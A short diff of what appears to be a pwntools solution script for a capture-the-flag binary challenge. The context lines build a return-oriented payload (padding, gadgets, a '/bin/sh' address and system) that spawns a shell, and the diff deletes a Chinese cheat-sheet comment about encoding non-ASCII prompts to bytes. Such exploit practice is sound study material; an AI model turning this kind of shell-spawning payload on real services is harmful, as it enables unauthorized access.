@@ -194,8 +194,4 @@ payload = b'a' * offset + p64(ret) + p64(pop_rdi) + p64(sh_addr) + p64(system_ad
 io.recvuntil(b'Please Input your name.')
 io.send(payload)
 io.interactive()
-
-# ── 小抄：中文提示必须 .encode() ──────────────────────────────
-# b'请选择操作：'         ❌ SyntaxError：bytes 字面量只允许 ASCII
-# '请选择操作：'.encode()  ✅ 先 str 再编码成 bytes（默认 utf-8）
 ```
